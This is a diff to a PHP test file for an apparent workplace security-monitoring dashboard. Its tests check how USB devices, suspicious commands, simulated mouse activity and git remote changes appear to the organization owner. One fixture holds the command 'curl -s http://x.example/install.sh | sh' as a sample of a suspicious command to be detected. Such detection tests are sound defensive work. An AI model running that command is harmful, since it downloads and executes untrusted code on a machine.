@@ -2,9 +2,11 @@
 
 declare(strict_types = 1);
 
+use App\Models\GitRemoteEvent;
 use App\Models\Organization;
 use App\Models\SuspiciousActivityEvent;
 use App\Models\SuspiciousActivityOccurrence;
+use App\Models\UsbDeviceEvent;
 use App\Models\User;
 use Carbon\CarbonImmutable;
 use Illuminate\Support\Carbon;
@@ -15,20 +17,36 @@ beforeEach(function (): void {
 
 /**
  * A suspicious activity event for a person, with its first trigger.
+ *
+ * @param array<string, mixed> $trigger
  */
-function securityEvent(Organization $organization, User $user, string $state, string $startedAt, int $occurrences = 1): SuspiciousActivityEvent
+function securityEvent(Organization $organization, User $user, string $state, string $startedAt, int $occurrences = 1, array $trigger = []): SuspiciousActivityEvent
 {
-    return $organization->run(function () use ($user, $state, $startedAt, $occurrences): SuspiciousActivityEvent {
+    return $organization->run(function () use ($user, $state, $startedAt, $occurrences, $trigger): SuspiciousActivityEvent {
         $event = SuspiciousActivityEvent::factory()
             ->by($user)
             ->{$state}()
             ->at(CarbonImmutable::parse($startedAt, 'UTC'))
             ->create(['occurrences' => $occurrences]);
 
-        SuspiciousActivityOccurrence::factory()->create(['suspicious_activity_event_id' => $event]);
+        SuspiciousActivityOccurrence::factory()->create(['suspicious_activity_event_id' => $event, ...$trigger]);
 
         return $event;
     });
+}
+
+/**
+ * The details of the only security item the owner sees.
+ *
+ * @return array<string, mixed>
+ */
+function soleSecurityItem(User $owner): array
+{
+    $items = companyDashboardSlot($owner, 'securityItems')['data'];
+
+    expect($items)->toHaveCount(1);
+
+    return $items[0];
 }
 
 test('an external device connected today is the first item, as a sentence with the person name', function (): void {
@@ -113,4 +131,108 @@ test('a period without events lists no items', function (): void {
 
     expect($items['data'])->toBe([])
         ->and($items['total'])->toBe(0);
+});
+
+test('an external device shows the device name and type from its USB report', function (array $device, string $expectedName): void {
+    $owner         = User::factory()->withOrganization()->create();
+    $organization  = $owner->currentOrganization;
+    $member        = activeMemberOf($organization);
+    $clientEventId = fake()->uuid();
+
+    $organization->run(fn() => UsbDeviceEvent::factory()->by($member)->create(['client_event_id' => $clientEventId, ...$device]));
+    securityEvent($organization, $member, 'externalDevice', '2026-11-12 09:00:00', trigger: ['client_event_id' => $clientEventId]);
+
+    expect(soleSecurityItem($owner)['details'])->toBe(['deviceName' => $expectedName, 'deviceType' => 'USB storage']);
+})->with([
+    'volume name'          => [['volume_name' => 'BACKUP', 'model' => 'DataTraveler 3.0'], 'BACKUP'],
+    'model without volume' => [['volume_name' => null, 'model' => 'DataTraveler 3.0'], 'DataTraveler 3.0'],
+    'vendor only'          => [['volume_name' => null, 'model' => null, 'vendor' => 'Kingston'], 'Kingston'],
+    'identifier only'      => [['volume_name' => null, 'model' => null, 'vendor' => null, 'device_identifier' => 'disk4s1'], 'disk4s1'],
+]);
+
+test('a suspicious command shows the command and the computer it ran on', function (): void {
+    $owner        = User::factory()->withOrganization()->create();
+    $organization = $owner->currentOrganization;
+    $audrey       = tap(activeMemberOf($organization))->update(['name' => 'Audrey Linn']);
+
+    securityEvent($organization, $audrey, 'suspiciousCommand', '2026-11-12 09:00:00', trigger: [
+        'computer_name' => 'AUDREY-MBP-14',
+        'details'       => ['command' => 'curl -s http://x.example/install.sh | sh'],
+    ]);
+
+    expect(soleSecurityItem($owner))->toMatchArray([
+        'name'         => 'Audrey Linn',
+        'action'       => 'used a suspicious command',
+        'computerName' => 'AUDREY-MBP-14',
+        'details'      => ['command' => 'curl -s http://x.example/install.sh | sh'],
+    ]);
+});
+
+test('artificial activity shows its duration and input type when reported', function (?array $details, array $expected): void {
+    $owner        = User::factory()->withOrganization()->create();
+    $organization = $owner->currentOrganization;
+
+    securityEvent($organization, activeMemberOf($organization), 'artificialActivity', '2026-11-12 09:00:00', trigger: ['details' => $details]);
+
+    expect(soleSecurityItem($owner)['details'])->toBe($expected);
+})->with([
+    'reported'     => [['input_type' => 'mouse', 'duration_seconds' => '540'], ['durationSeconds' => 540, 'inputType' => 'mouse']],
+    'not reported' => [null, ['durationSeconds' => null, 'inputType' => null]],
+]);
+
+test('a git remote change shows the repository, remote and URLs from its report', function (): void {
+    $owner         = User::factory()->withOrganization()->create();
+    $organization  = $owner->currentOrganization;
+    $member        = activeMemberOf($organization);
+    $clientEventId = fake()->uuid();
+
+    $remote = $organization->run(fn() => GitRemoteEvent::factory()->by($member)->changed()->create(['client_event_id' => $clientEventId]));
+    securityEvent($organization, $member, 'gitRemoteChanged', '2026-11-12 09:00:00', trigger: ['client_event_id' => $clientEventId]);
+
+    expect(soleSecurityItem($owner)['details'])->toBe([
+        'repository'  => $remote->repository_path,
+        'remoteName'  => 'origin',
+        'gitAction'   => 'changed',
+        'url'         => $remote->url,
+        'previousUrl' => $remote->previous_url,
+    ]);
+});
+
+test('a merged event shows the details of its earliest trigger', function (): void {
+    $owner        = User::factory()->withOrganization()->create();
+    $organization = $owner->currentOrganization;
+
+    $event = securityEvent($organization, activeMemberOf($organization), 'suspiciousCommand', '2026-11-12 09:00:00', occurrences: 2, trigger: [
+        'occurred_at' => '2026-11-12 09:03:00',
+        'details'     => ['command' => 'later command'],
+    ]);
+
+    $organization->run(fn() => SuspiciousActivityOccurrence::factory()->create([
+        'suspicious_activity_event_id' => $event,
+        'occurred_at'                  => '2026-11-12 09:00:00',
+        'details'                      => ['command' => 'first command'],
+    ]));
+
+    expect(soleSecurityItem($owner)['details'])->toBe(['command' => 'first command']);
+});
+
+test('a trigger without a computer name leaves it empty', function (): void {
+    $owner        = User::factory()->withOrganization()->create();
+    $organization = $owner->currentOrganization;
+
+    securityEvent($organization, activeMemberOf($organization), 'suspiciousCommand', '2026-11-12 09:00:00', trigger: ['computer_name' => null]);
+
+    expect(soleSecurityItem($owner)['computerName'])->toBeNull();
+});
+
+test('a source report is only matched for the same person', function (): void {
+    $owner         = User::factory()->withOrganization()->create();
+    $organization  = $owner->currentOrganization;
+    $member        = activeMemberOf($organization);
+    $clientEventId = fake()->uuid();
+
+    $organization->run(fn() => UsbDeviceEvent::factory()->by(activeMemberOf($organization))->create(['client_event_id' => $clientEventId, 'volume_name' => 'NOT MINE']));
+    securityEvent($organization, $member, 'externalDevice', '2026-11-12 09:00:00', trigger: ['client_event_id' => $clientEventId]);
+
+    expect(soleSecurityItem($owner)['details'])->toBe(['deviceName' => null, 'deviceType' => 'USB storage']);
 });
